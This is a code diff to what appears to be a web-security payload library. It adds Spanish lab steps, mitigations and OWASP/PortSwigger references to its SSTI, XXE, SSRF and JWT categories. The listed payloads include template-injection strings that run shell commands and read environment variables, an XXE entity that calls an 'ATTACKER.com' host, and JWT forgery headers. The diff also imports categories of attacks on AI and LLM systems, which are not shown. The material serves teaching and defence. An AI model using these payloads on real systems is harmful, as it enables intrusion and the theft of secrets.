@@ -1,9 +1,23 @@
+import { aiSecurityCategories } from "./ai-security-payloads"
+import { modernWebCategories } from "./modern-web-payloads"
+
+export interface PayloadReference {
+  label: string
+  url: string
+}
+
 export interface PayloadCategory {
   title: string
   description: string
   tag: string
   tagColor: string
   payloads: string[]
+  /** Reproducible, isolated lab walkthrough using fictitious data / your own authorized environment. */
+  lab?: string
+  /** Defensive guidance: how to prevent or remediate this class of issue. */
+  mitigation?: string
+  /** Official / authoritative references (OWASP, W3C, FIDO, specs, NVD/CISA). */
+  references?: PayloadReference[]
 }
 
 export const sqliClassic: PayloadCategory = {
@@ -474,6 +488,13 @@ export const sstiPayloads: PayloadCategory = {
     "{{this.constructor.constructor('return process.env')()}}",
     '{{this.constructor.constructor(\'return require("child_process").execSync("id").toString()\')()}}',
   ],
+  lab:
+    "Reproduce en una app de laboratorio (Flask+Jinja2 o los labs SSTI de PortSwigger) renderizando entrada del usuario en la plantilla. Empieza por '{{7*7}}' para detectar el motor y escala solo en tu entorno. Datos ficticios.",
+  mitigation:
+    "No renderices entrada del usuario como plantilla; usa plantillas lógicas-sin-código o sandbox; pasa datos como contexto, nunca como fuente de la plantilla; aplica allow-list de variables y escapado por defecto.",
+  references: [
+    { label: "PortSwigger — Server-side template injection", url: "https://portswigger.net/web-security/server-side-template-injection" },
+  ],
 }
 
 export const pathTraversal: PayloadCategory = {
@@ -580,6 +601,14 @@ export const xxePayloads: PayloadCategory = {
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "jar:http://ATTACKER.com/xxe.jar!/xxe.txt">]>
 <root>&xxe;</root>`,
   ],
+  lab:
+    "Monta un endpoint de laboratorio que parsee XML del usuario con DTD habilitado. Prueba la lectura de un fichero ficticio local y el OOB-exfil contra un servidor que tú controles en localhost. Labs XXE de PortSwigger como alternativa.",
+  mitigation:
+    "Desactiva resolución de DTD/entidades externas en el parser (FEATURE_SECURE_PROCESSING, disallow-doctype-decl); usa formatos menos peligrosos (JSON) cuando sea posible; actualiza librerías XML; filtra/allow-list de egress para evitar OOB.",
+  references: [
+    { label: "OWASP — XXE Prevention Cheat Sheet", url: "https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html" },
+    { label: "PortSwigger — XXE injection", url: "https://portswigger.net/web-security/xxe" },
+  ],
 }
 
 export const ssrfPayloads: PayloadCategory = {
@@ -630,6 +659,12 @@ export const ssrfPayloads: PayloadCategory = {
     `http://0x7f.0x00.0x00.0x01/`,
     `http://0177.0000.0000.0001/`,
     `http://127.000.000.001/`,
+  ],
+  mitigation:
+    "Valida y aplica allow-list de destinos; resuelve el DNS y bloquea rangos internos/link-local (127.0.0.0/8, 169.254.0.0/16, 10/8, 172.16/12, 192.168/16, ::1); no sigas redirects a destinos internos; desactiva esquemas peligrosos (file/gopher/dict); segmenta egress y exige IMDSv2. Ver también la categoría 'Cloud — SSRF a Metadata (IMDS)'.",
+  references: [
+    { label: "OWASP — SSRF Prevention Cheat Sheet", url: "https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html" },
+    { label: "PortSwigger — SSRF labs", url: "https://portswigger.net/web-security/ssrf" },
   ],
 }
 
@@ -747,6 +782,21 @@ export const jwtAttacks: PayloadCategory = {
     '{"sub":"admin","aud":"https://target.com","exp":9999999999,"iss":"https://trusted-issuer.com"}',
     // Nested JWT / token embedding
     '{"token":"eyJhbGciOiJub25lIn0.eyJhZG1pbiI6dHJ1ZX0."}',
+    // jwk header injection — adjuntar la propia clave pública en el header
+    '{"alg":"RS256","typ":"JWT","jwk":{"kty":"RSA","n":"<ATTACKER_MODULUS>","e":"AQAB"}}',
+    // Psychic signature (ECDSA) — CVE-2022-21449: firma r=0,s=0 aceptada por implementaciones vulnerables
+    "ES256 psychic signature: firma con r=0 y s=0 (bytes nulos) -> válida en libs Java 15-18 sin parche (CVE-2022-21449)",
+    // cty / typ confusion y kid path a archivo conocido para HMAC predecible
+    '{"alg":"HS256","typ":"JWT","kid":"/proc/self/environ"}',
+  ],
+  lab:
+    "Usa el laboratorio 'JWT' gratuito de PortSwigger o un servicio local con una clave débil. Reproduce: (1) alg:none, (2) confusión RS256->HS256 con la clave pública como secreto HMAC, (3) jku/jwk apuntando a un JWKS que tú controlas en localhost. El JWT Editor de esta herramienta ayuda a construir los tokens. Usa claves y datos ficticios.",
+  mitigation:
+    "Fija el algoritmo esperado en el servidor (no confíes en el 'alg' del header); rechaza 'none'; separa claves por algoritmo; ignora/allow-list jku/x5u/jwk y kid; valida iss/aud/exp; usa secretos HS largos y aleatorios; parchea libs ECDSA (CVE-2022-21449).",
+  references: [
+    { label: "OWASP — JWT for Java Cheat Sheet", url: "https://cheatsheetseries.owasp.org/cheatsheets/JSON_Web_Token_for_Java_Cheat_Sheet.html" },
+    { label: "PortSwigger — JWT attacks (labs)", url: "https://portswigger.net/web-security/jwt" },
+    { label: "NVD — CVE-2022-21449 (psychic signature)", url: "https://nvd.nist.gov/vuln/detail/CVE-2022-21449" },
   ],
 }
 
@@ -1727,4 +1777,9 @@ export const allPayloadCategories: PayloadCategory[] = [
   httpParameterPollution,
   cachePoisoning,
   sqlTruncation,
+  // ── Web moderna 2026: auth (Passkeys/WebAuthn), cloud/contenedores,
+  //    supply-chain, HTTP/2-3 smuggling, DOM clobbering, OAuth moderno ──
+  ...modernWebCategories,
+  // ── Seguridad de IA / LLM / Agentes / MCP (OWASP GenAI 2026) ──
+  ...aiSecurityCategories,
 ]
